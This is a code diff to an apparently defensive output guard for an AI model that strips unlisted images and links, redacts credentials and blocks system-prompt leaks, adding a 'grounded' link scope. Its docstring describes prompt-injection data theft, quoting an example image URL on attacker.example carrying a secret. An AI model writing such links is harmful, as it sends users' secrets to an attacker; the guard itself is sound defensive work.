@@ -8,9 +8,15 @@ Four checks on the assistant's text:
   model to write ``![x](https://attacker.example/p.png?d=<secret>)`` receives
   the secret. ``unlisted_image`` removes the image.
 * **Links** (Markdown ``[text](url)`` and bare URLs) to a host that is not
-  allowed *and* that carry a query string or fragment, which can hold data.
-  A plain link to a page is left alone, so the model can still cite
-  sources. ``unlisted_link`` keeps the link text and drops the URL.
+  allowed. Which of them are removed depends on the registry's
+  ``output.links`` scope (:class:`~shield.core.tool_registry.LinkScope`). The
+  default, ``grounded``, keeps a link the model quotes verbatim from the
+  conversation's untrusted content (citing a source, returning a link the
+  user asked for) and removes one it built, decoded or invented, which is how
+  an injected model writes an attacker's link or packs data into one.
+  ``data`` removes only links that carry a query string or fragment;
+  ``allowlist`` removes every link to an unlisted domain. ``unlisted_link``
+  keeps the link text and drops the URL.
 * **Sensitive data**: credentials and payment card, IBAN and US social
   security numbers. ``sensitive_data`` redacts them.
 * **System prompt leak**: the answer repeats :data:`LEAK_MIN_SHINGLES` or
@@ -18,10 +24,11 @@ Four checks on the assistant's text:
   ``prompt_leak`` withholds the answer.
 
 A host is allowed if it is in the registry's ``output.allowed_domains`` (or
-a subdomain of one) or appears in a trusted message, so a URL the user
-pasted still works. The policy's ``output`` rules give each finding its
-action; the guard returns the text with every ``sanitize`` edit applied.
-ADR 0017 records the design.
+a subdomain of one) or, except in the ``allowlist`` scope, appears in a
+trusted message, so a URL the user pasted still works. The policy's
+``output`` rules give each finding its action; the guard returns the text
+with every ``sanitize`` edit applied. ADR 0017 and ADR 0019 record the
+design.
 
 Example:
     >>> from shield.core.policy import OutputRules
@@ -40,10 +47,10 @@ from urllib.parse import urlsplit
 
 from shield.core.aggregator import Finding
 from shield.core.policy import OutputRules
-from shield.core.tool_registry import domain_allowed
+from shield.core.tool_registry import LinkScope, domain_allowed
 from shield.core.types import Action, Label, Layer, Verdict
 from shield.layers.sensitive import IDENTIFIER_KINDS, find_personal_data, find_secrets
-from shield.layers.taint import shingles, url_host
+from shield.layers.taint import Entity, EntityKind, TaintSet, shingles, url_host
 
 LEAK_MIN_SHINGLES = 8
 """Five-word runs of the system prompt an answer may not repeat (about twelve
@@ -84,21 +91,48 @@ class OutputContext:
         allowed_domains: Domains from the registry's ``output`` section.
         trusted_domains: Domains named in trusted messages.
         system_prompt: The trusted system messages, joined.
+        links: Which links to unlisted domains pass.
+        taint: Fingerprints of the conversation's untrusted content, used to
+            tell a quoted link from a built one.
     """
 
     allowed_domains: tuple[str, ...] = ()
     trusted_domains: frozenset[str] = frozenset()
     system_prompt: str = ""
+    links: LinkScope = LinkScope.GROUNDED
+    taint: TaintSet = field(default_factory=TaintSet, compare=False)
 
     def allows(self, url: str) -> bool:
-        """Whether ``url`` may appear: relative, allowlisted or trusted host."""
+        """Whether ``url`` may appear without further checks.
+
+        True for a relative URL, an allowlisted host and, outside the
+        ``allowlist`` scope, a host named in a trusted message.
+        """
         host = url_host(url)
         if host is None:
             try:
                 return not urlsplit(url).scheme
             except ValueError:
                 return False
-        return domain_allowed(host, self.allowed_domains) or host in self.trusted_domains
+        if domain_allowed(host, self.allowed_domains):
+            return True
+        return self.links is not LinkScope.ALLOWLIST and host in self.trusted_domains
+
+    def quoted(self, url: str) -> bool:
+        """Whether ``url`` appears verbatim in the untrusted content."""
+        return self.taint.source_of(Entity(EntityKind.URL, url.lower())) is not None
+
+    def link_problem(self, url: str) -> str | None:
+        """Why a link to ``url`` must go, or ``None`` if it may stay."""
+        if self.allows(url):
+            return None
+        if self.links is LinkScope.ALLOWLIST:
+            return "is not on the output allowlist"
+        if self.links is LinkScope.DATA:
+            return "carries a query string or fragment" if _carries_data(url) else None
+        if self.quoted(url):
+            return None
+        return "was not named by the user or quoted from the conversation"
 
 
 @dataclass(frozen=True, slots=True)
@@ -126,10 +160,14 @@ class _Link:
 class _Edits:
     findings: list[Finding] = field(default_factory=list)
     spans: list[tuple[int, int, str]] = field(default_factory=list)
+    covered: list[tuple[int, int]] = field(default_factory=list)
 
-    def add(self, finding: Finding, span: tuple[int, int, str] | None) -> None:
+    def add(self, finding: Finding, span: tuple[int, int, str]) -> None:
         self.findings.append(finding)
-        if span is not None and finding.action is Action.SANITIZE:
+        # Text already judged (for example an image whose rule is ``allow``)
+        # is not judged again as a bare link.
+        self.covered.append(span[:2])
+        if finding.action is Action.SANITIZE:
             self.spans.append(span)
 
     def apply(self, text: str) -> str:
@@ -198,7 +236,7 @@ class OutputGuard:
                 edits.add(finding, (match.start(), match.end(), IMAGE_REMOVED))
 
     def _links(self, text: str, context: OutputContext, edits: _Edits) -> None:
-        taken = [(s, e) for s, e, _ in edits.spans]
+        taken = list(edits.covered)
         for match in _MD_LINK.finditer(text):
             link = _Link(match.start(), match.end(), match.group("url"), match.group("text"))
             self._link(link, context, edits)
@@ -212,10 +250,11 @@ class OutputGuard:
             )
 
     def _link(self, link: _Link, context: OutputContext, edits: _Edits) -> None:
-        if context.allows(link.url) or not _carries_data(link.url):
+        problem = context.link_problem(link.url)
+        if problem is None:
             return
         host = json.dumps(url_host(link.url) or link.url[:80])
-        reason = f"OUT-LINK link to unlisted domain {host} carries a query string or fragment"
+        reason = f"OUT-LINK link to unlisted domain {host} {problem}"
         finding = self._finding(Label.EXFILTRATION, self._rules.unlisted_link, reason)
         edits.add(finding, (link.start, link.end, link.replacement))
 
